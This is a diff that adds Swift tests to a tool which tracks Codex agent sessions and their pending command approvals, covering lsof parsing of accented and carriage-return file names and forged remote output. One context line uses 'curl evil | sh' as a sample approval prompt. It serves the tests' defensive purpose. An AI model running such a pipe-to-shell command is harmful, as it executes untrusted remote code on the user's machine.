@@ -213,6 +213,27 @@ struct CodexOpenRolloutTests {
             == ApprovalPrompt("curl evil | sh"))
     }
 
+    /// So is every other thread's found after it. A subagent that started
+    /// asking while the look went on had no rollout when the others were
+    /// listed, and `y` answered it unseen if the row's own request had been
+    /// answered at the terminal by then.
+    @Test func aThreadThatStartsDuringTheLookIsWeighed() throws {
+        let home = FileManager.default.temporaryDirectory
+            .appendingPathComponent("codex-started-\(UUID().uuidString)")
+        defer { try? FileManager.default.removeItem(at: home) }
+        // Any old rollout is what makes the press look at all.
+        try Self.write([
+            Rollout(id: Self.session, lines: Self.parent),
+            Rollout(id: Self.stranger, lines: Self.asking(id: Self.stranger, session: Self.stranger), age: Self.window + 60),
+        ], in: home)
+        let processes = CodexHoldersAsked(answer: CodexHolders([Self.session].map(Self.name))) {
+            try? Self.write([Rollout(id: Self.child, lines: Self.asking())], in: home)
+        }
+        let id = try #require(UUID(uuidString: Self.session))
+        #expect(CodexAnswerCheck.livePending(sessionID: id, home: home, processes: processes)
+            == .unreadable(CodexMonitor.otherThreadReason))
+    }
+
     /// When the look for open files itself fails, an old rollout may be
     /// open or not. That is not "nobody holds it", so nothing is approvable
     /// while there is one, and the row says why.
@@ -227,6 +248,27 @@ struct CodexOpenRolloutTests {
         let alone = try parentRow(beside: [], open: nil)
         #expect(alone.row == ApprovalPrompt("ls"))
         #expect(alone.press == ApprovalPrompt("ls"))
+    }
+
+    /// Codex has the asking session's own rollout open for as long as it
+    /// asks. A look that answered and does not name that one missed it, for
+    /// whatever reason, so it may have missed an old one too.
+    @Test func aLookThatMissedTheSessionItselfIsNotNobody() throws {
+        let old = Rollout(id: Self.child, lines: Self.asking(), age: Self.window + 60)
+        for open in [[], [Self.stranger]] {
+            let seen = try parentRow(beside: [old], open: open)
+            #expect(seen.row == .unreadable(CodexMonitor.holdersUnknownReason), "\(open)")
+            #expect(seen.press == .unreadable(CodexMonitor.holdersUnknownReason), "\(open)")
+        }
+        // With no old rollout there was none to miss, and one it did name
+        // is weighed like any other thread.
+        let alone = try parentRow(beside: [], open: [])
+        #expect(alone.row == ApprovalPrompt("ls"))
+        #expect(alone.press == ApprovalPrompt("ls"))
+        let quiet = Rollout(id: Self.child, lines: Self.asking() + [CodexLines.ended], age: Self.window + 60)
+        let named = try parentRow(beside: [quiet], open: [Self.child])
+        #expect(named.row == ApprovalPrompt("ls"))
+        #expect(named.press == ApprovalPrompt("ls"))
     }
 }
 
@@ -261,6 +303,45 @@ struct CodexHolderSweepTests {
         #expect(TerminalFocuser.codexPidsBySessionSuffix(
             sessionsRoot: home.appendingPathComponent(".codex/sessions").path,
             sweep: { "p7\nn\(printed)" }) == [key: 7])
+    }
+
+    /// lsof writes a character outside ASCII as escapes unless a locale tells
+    /// it better, and an app started from Finder has none. With a folder in
+    /// the way whose name has an accent nothing it printed matched, and every
+    /// rollout there read as open in no process.
+    @Test func theRealSweepReadsAnAccent() throws {
+        let home = FileManager.default.temporaryDirectory
+            .appendingPathComponent("codex-accent-\(UUID().uuidString)")
+        defer { try? FileManager.default.removeItem(at: home) }
+        let kept = home.appendingPathComponent("D\u{e9}veloppement \u{66f8}/codex")
+        try FileManager.default.createDirectory(at: kept, withIntermediateDirectories: true)
+        try FileManager.default.createSymbolicLink(
+            at: home.appendingPathComponent(".codex"), withDestinationURL: kept)
+        try CodexOpenRolloutTests.write(
+            [.init(id: CodexOpenRolloutTests.child, lines: CodexOpenRolloutTests.asking())], in: home)
+        let root = home.appendingPathComponent(".codex/sessions")
+        let handle = try FileHandle(forReadingFrom: root.appendingPathComponent("2026/08/01/\(name)"))
+        defer { try? handle.close() }
+        let holders = try #require(TerminalFocuser.codexPidsBySessionSuffix(
+            sessionsRoot: root.path, sweep: { TerminalFocuser.openFiles(environment: [:]) }))
+        #expect(holders[key] != nil)
+    }
+
+    /// A name may end in a carriage return, which Swift takes together with
+    /// the newline after it for one character. The line that followed was
+    /// read as part of that name, and the rollout on it as open in no
+    /// process, or as the process before's.
+    @Test func aNameWithACarriageReturnHidesNothing() throws {
+        let root = "/home/a/.codex/sessions", held = "\(root)/2026/08/01/\(name)"
+        #expect(TerminalFocuser.codexPids(
+            inLsofOutput: "p7\nn\(root)/x\r\nn\(held)", sessionsRoot: root) == [key: 7])
+        #expect(TerminalFocuser.codexPids(
+            inLsofOutput: "p6\nn\(root)/x\r\np7\nn\(held)", sessionsRoot: root) == [key: 7])
+        // Nor can one from a host pass for lines of its own.
+        let mirror = RemoteMirror(root: URL(fileURLWithPath: "/tmp/codex-holder-mirror"))
+        let forged = RemoteCodexRolloutTests.codex(6, open: ["\(root)/x\r\np9\r\nn\(held)"])
+        #expect(RemoteProcessFacts(processes: [forged], failed: false, mirror: mirror)
+            .codexPidsBySessionSuffix(sessionsRoot: try #require(mirror.local(root)).path) == [:])
     }
 
     /// The real sweep, for a rollout this process holds open itself.
